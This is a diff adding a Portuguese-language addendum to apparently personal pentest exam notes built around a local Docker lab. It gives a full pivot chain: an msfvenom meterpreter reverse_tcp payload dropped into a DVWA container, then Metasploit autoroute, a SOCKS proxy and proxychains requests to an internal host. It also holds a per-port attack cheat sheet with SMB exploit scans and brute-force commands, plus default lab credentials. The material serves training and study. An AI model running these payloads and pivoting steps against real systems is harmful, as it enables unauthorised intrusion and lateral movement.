@@ -970,6 +970,83 @@ searchsploit eternalblue                                   -> 3 exploits (42031.
 hydra ftp (2121)                                            -> login: msfadmin  password: msfadmin  (1s)
 ```
 
+---
+
+# ADENDO 25/DEZ — VÉSPERA: PIVÔ REVALIDADO PONTA A PONTA (19:55–20:00)
+
+Lab subiu do zero: `bash lab_up.sh` → DVWA 302 · Juice 200 · SSH 2222 · FTP 2121 · SMB .11/.12/.50 UP.
+
+## E.1 — Cenário E validado hoje com meterpreter de verdade
+
+Cadeia que rodou (receita para copiar no exame trocando os IPs):
+
+```bash
+# 1) foothold meterpreter (no exame vem do exploit/RCE; aqui simulei com o DVWA, que é o host de borda 172.20.0.4)
+msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=172.20.0.1 LPORT=4445 -f elf -o ~/m.elf
+docker cp ~/m.elf libertus-dvwa:/tmp/m && docker exec libertus-dvwa chmod +x /tmp/m
+
+# 2) msfconsole — resource script (o que eu mandei rodar):
+#    use multi/handler; set PAYLOAD linux/x64/meterpreter/reverse_tcp; set LHOST 0.0.0.0;
+#    set LPORT 4445; set ExitOnSession false; exploit -j
+#    → sessão 1 aberta (172.20.0.4)
+docker exec -d libertus-dvwa /tmp/m          # dispara o foothold
+
+# 3) rota (SÓ meterpreter; shell não roteia TCP)
+use post/multi/manage/autoroute
+set SESSION 1
+set SUBNET 172.20.0.0
+set NETMASK 255.255.0.0
+run
+route print
+# -> 172.20.0.0 /255.255.0.0  Session 1
+# -> 172.30.0.0 /255.255.255.0 Session 1   (o autoroute achou as duas redes sozinho)
+
+# 4) proxy
+use auxiliary/server/socks_proxy
+set SRVPORT 1080
+set VERSION 5
+run -j
+
+# 5) atacar a rede interna pelo proxy
+proxychains4 -q curl -si http://172.20.0.3:8081/
+# -> HTTP/1.1 200 OK  |  X-Powered-By: PHP/8.3.35
+
+# 6) PROVA (é isto que fecha questão de pivô)
+docker logs pivot-internal
+# -> 172.20.0.4:36368 [200]: GET /     <-- origem é o host de borda, não o atacante
+```
+
+Lição que vale para a prova: "o curl respondeu 200" não prova nada (o host alcança o alvo direto).
+**Prova de pivô = IP de origem no log do alvo = o host de borda.**
+
+Depois de validar: `bash pivot_up.sh down` (libera porta). O lab de pivô fica parado por padrão.
+
+## E.2 — Tabela de bolso do dia (o que medir hoje, 25/dez)
+
+| Porta | Primeiro comando | Ferramenta que funciona AQUI |
+|---|---|---|
+| 445 | `nmap -p445 -Pn --script smb-os-discovery,smb-vuln-ms17-010,smb-enum-shares IP` | msf 6.4.126 ✅ |
+| 21 | `nmap -p21 -Pn --script ftp-anon,ftp-vsftpd-backdoor IP` | hydra FTP ✅ (1 s) |
+| 22 | `msf> use auxiliary/scanner/ssh/ssh_login` | msf ✅ · ssh_brute.py ✅ · hydra ❌ |
+| 80/443/8080 | `curl -si http://IP` + `gobuster dir -u http://IP -w wordlists/common.txt` | gobuster 3.8.2 ✅ |
+| 8080 (login) | `hydra ... http-post-form` só se NÃO houver CSRF token | hydra ✅ com ressalva (mente em CSRF) |
+| rede nova | meterpreter → `autoroute` → `socks_proxy` → `proxychains4 curl` | validado hoje ✅ |
+
+## E.3 — Estado dos alvos (25/dez, 20:00)
+
+| Cenário | Alvo | Estado |
+|---|---|---|
+| A — SMB | 172.28.77.11 (SMB1) / .12 (SMB2) / .50 (relayable) | ✅ UP · shares publico/financeiro/rh/IPC$ via impacket |
+| B — FTP | 127.0.0.1:2121 | ✅ UP — hydra achou msfadmin:msfadmin em 1 s |
+| C — Web | localhost:8080 (DVWA) / 3000 (Juice) | ✅ DVWA 302, Juice 200 |
+| D — SSH | 127.0.0.1:2222 | ✅ UP — ssh_brute.py 0,1 s (msfadmin:msfadmin) |
+| E — Pivot | `pivot_up.sh` | ✅ subiu, validado ponta a ponta, e derrubado depois |
+
+## E.4 — Armadilha de shell nova (confirmada hoje)
+
+`john --wordlist=~/...` **não expande o tilde** → `No such file or directory`. Usar caminho
+absoluto ou `"$HOME/..."`. Vale para toda flag com `=` (`--wordlist=`, `-w`, `-P`).
+
 
 
 
